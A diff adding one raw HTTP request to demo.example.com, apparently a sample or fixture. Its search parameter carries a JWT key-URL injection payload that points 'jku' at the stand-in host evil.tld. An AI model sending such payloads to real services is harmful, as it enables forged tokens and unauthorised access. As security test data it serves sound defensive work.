@@ -1,0 +1,4 @@
+GET /a?search={"jku":"https://evil.tld/jwks.json","alg":"RS256"} HTTP/1.1
+Host: demo.example.com
+Connection: close
+
